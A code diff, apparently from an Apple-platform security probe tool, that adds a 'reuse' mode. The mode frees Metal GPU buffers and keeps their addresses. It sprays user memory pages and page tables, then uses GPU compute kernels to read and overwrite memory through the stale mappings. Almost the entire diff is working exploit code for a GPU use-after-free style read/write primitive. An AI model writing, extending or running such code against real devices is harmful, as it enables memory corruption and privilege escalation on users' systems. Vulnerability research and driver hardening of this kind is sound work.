@@ -1389,6 +1389,134 @@ static void ProbeRunRace(uint64_t slide, void (^add)(NSString*)) {
     }
 }
 
+static void ProbeRunReuse(uint64_t slide, void (^add)(NSString*)) {
+    (void)slide;
+    @autoreleasepool {
+        id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+        id<MTLCommandQueue> q = dev ? [dev newCommandQueue] : nil;
+        if (!dev || !q) {
+            add(@"reuse: no Metal");
+            return;
+        }
+        NSString* src = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                         "kernel void touch(device uint *b [[buffer(0)]], constant uint &idx [[buffer(1)]], constant uint &val [[buffer(2)]]) { b[idx] = val; }\n"
+                         "kernel void peek(device uint *b [[buffer(0)]], constant long &delta [[buffer(1)]], device uint *out [[buffer(2)]]) { device uint *p = (device uint *)((device char *)b + delta); out[0] = *p; }\n"
+                         "kernel void poke(device uint *b [[buffer(0)]], constant long &delta [[buffer(1)]], constant uint &val [[buffer(2)]], device uint *out [[buffer(3)]]) { device uint *p = (device uint *)((device char *)b + delta); *p = val; out[0] = *p; }\n";
+        NSError* err = nil;
+        id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
+        id<MTLComputePipelineState> touchPso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"touch"] error:nil] : nil;
+        id<MTLComputePipelineState> peekPso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"peek"] error:nil] : nil;
+        id<MTLComputePipelineState> pokePso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"poke"] error:nil] : nil;
+        if (!touchPso || !peekPso || !pokePso) {
+            add(@"reuse: pipeline fail");
+            return;
+        }
+        id<MTLBuffer> keeper = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
+        id<MTLBuffer> outBuf = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
+        uint64_t keeperAddr = (uint64_t)keeper.gpuAddress;
+        add([NSString stringWithFormat:@"reuse: keeper gpu=%#llx", (unsigned long long)keeperAddr]);
+        int reuseHits = 0, pteHits = 0;
+
+        for (int trial = 0; trial < 16; ++trial) {
+            uint64_t victimAddr = 0;
+            BOOL touched = NO;
+            @autoreleasepool {
+                id<MTLBuffer> victim = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
+                victimAddr = (uint64_t)victim.gpuAddress;
+                if (victim && victim.contents) {
+                    ((uint32_t*)victim.contents)[0] = 0x12345678u;
+                    uint32_t idx = 0, val = 0x11111111u;
+                    id<MTLCommandBuffer> cb = [q commandBuffer];
+                    id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
+                    [enc setComputePipelineState:touchPso];
+                    [enc setBuffer:victim offset:0 atIndex:0];
+                    [enc setBytes:&idx length:sizeof(idx) atIndex:1];
+                    [enc setBytes:&val length:sizeof(val) atIndex:2];
+                    [enc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+                    [enc endEncoding];
+                    [cb commit];
+                    [cb waitUntilCompleted];
+                    touched = (((uint32_t*)victim.contents)[0] == 0x11111111u);
+                }
+            }
+            if (!touched) {
+                add([NSString stringWithFormat:@"reuse: trial=%d touch-fail", trial]);
+                continue;
+            }
+            long delta = (long)(victimAddr - keeperAddr);
+            if ((trial % 2) == 0) {
+                /* Even trials: user-page spray. */
+                enum { kPages = 512 };
+                uint8_t* reg = mmap(NULL, (size_t)kPages * 0x4000u, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+                if (reg == MAP_FAILED) { add(@"reuse: mmap fail"); continue; }
+                for (int i = 0; i < kPages; ++i) {
+                    uint8_t* pg = reg + (size_t)i * 0x4000u;
+                    memset(pg, 0x44, 0x4000);
+                    ((uint32_t*)pg)[0] = 0x44440000u + (uint32_t)i;
+                }
+                id<MTLCommandBuffer> rcb = [q commandBuffer];
+                id<MTLComputeCommandEncoder> renc = [rcb computeCommandEncoder];
+                [renc setComputePipelineState:peekPso];
+                [renc setBuffer:keeper offset:0 atIndex:0];
+                [renc setBytes:&delta length:sizeof(delta) atIndex:1];
+                [renc setBuffer:outBuf offset:0 atIndex:2];
+                [renc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+                [renc endEncoding];
+                [rcb commit];
+                [rcb waitUntilCompleted];
+                uint32_t peekVal = ((const uint32_t*)outBuf.contents)[0];
+                int isUser = (peekVal >= 0x44440000u && peekVal < 0x44440000u + (uint32_t)kPages);
+                if (isUser) reuseHits++;
+                add([NSString stringWithFormat:@"reuse: trial=%d user-spray victim=%#llx peek=%#x user=%d status=%ld", trial,
+                     (unsigned long long)victimAddr, peekVal, isUser, (long)rcb.status]);
+                if (isUser) {
+                    int idx = (int)(peekVal - 0x44440000u);
+                    uint32_t marker = 0xC0FFEE04u;
+                    id<MTLCommandBuffer> pcb = [q commandBuffer];
+                    id<MTLComputeCommandEncoder> penc = [pcb computeCommandEncoder];
+                    [penc setComputePipelineState:pokePso];
+                    [penc setBuffer:keeper offset:0 atIndex:0];
+                    [penc setBytes:&delta length:sizeof(delta) atIndex:1];
+                    [penc setBytes:&marker length:sizeof(marker) atIndex:2];
+                    [penc setBuffer:outBuf offset:0 atIndex:3];
+                    [penc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+                    [penc endEncoding];
+                    [pcb commit];
+                    [pcb waitUntilCompleted];
+                    uint32_t after = ((uint32_t*)(reg + (size_t)idx * 0x4000u))[0];
+                    add([NSString stringWithFormat:@"reuse: trial=%d POUNCE user page[%d] now=%#x out=%#x status=%ld", trial, idx, after,
+                         ((const uint32_t*)outBuf.contents)[0], (long)pcb.status]);
+                }
+                munmap(reg, (size_t)kPages * 0x4000u);
+            } else {
+                /* Odd trials: page-table spray via sparse big mapping. */
+                size_t bigSize = 128u * 1024u * 1024u;
+                uint8_t* big = mmap(NULL, bigSize, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+                if (big == MAP_FAILED) { add(@"reuse: big mmap fail"); continue; }
+                for (size_t off = 0; off < bigSize; off += 32u * 1024u * 1024u) big[off] = 0x55;
+                big[bigSize - 1] = 0x55;
+                id<MTLCommandBuffer> rcb = [q commandBuffer];
+                id<MTLComputeCommandEncoder> renc = [rcb computeCommandEncoder];
+                [renc setComputePipelineState:peekPso];
+                [renc setBuffer:keeper offset:0 atIndex:0];
+                [renc setBytes:&delta length:sizeof(delta) atIndex:1];
+                [renc setBuffer:outBuf offset:0 atIndex:2];
+                [renc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+                [renc endEncoding];
+                [rcb commit];
+                [rcb waitUntilCompleted];
+                uint32_t peekVal = ((const uint32_t*)outBuf.contents)[0];
+                int looksPte = (peekVal != 0 && peekVal != 0x11111111u);
+                if (looksPte) pteHits++;
+                add([NSString stringWithFormat:@"reuse: trial=%d pte-spray victim=%#llx peek=%#x pteish=%d status=%ld", trial,
+                     (unsigned long long)victimAddr, peekVal, looksPte, (long)rcb.status]);
+                munmap(big, bigSize);
+            }
+        }
+        add([NSString stringWithFormat:@"reuse: done userHits=%d pteHits=%d", reuseHits, pteHits]);
+    }
+}
+
 void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
     void (^finish)(BOOL, NSString*) = [completion copy];
     NSString* probeMode = [mode copy] ?: @"full";
@@ -1406,6 +1534,7 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
     BOOL doSleepWatch = [probeMode isEqualToString:@"sleepwatch"];
     BOOL doStale = [probeMode isEqualToString:@"stale"];
     BOOL doRace = [probeMode isEqualToString:@"race"];
+    BOOL doReuse = [probeMode isEqualToString:@"reuse"];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       ProbeReportReset();
       NSMutableArray<NSString*>* lines = [NSMutableArray array];
@@ -1505,6 +1634,9 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
       }
       if (doRace) {
         ProbeRunRace(info.kernelSlide, add);
+      }
+      if (doReuse) {
+        ProbeRunReuse(info.kernelSlide, add);
       }
 
       add([@"counters@pre-deinit " stringByAppendingString:ProbeCountersSummary()]);
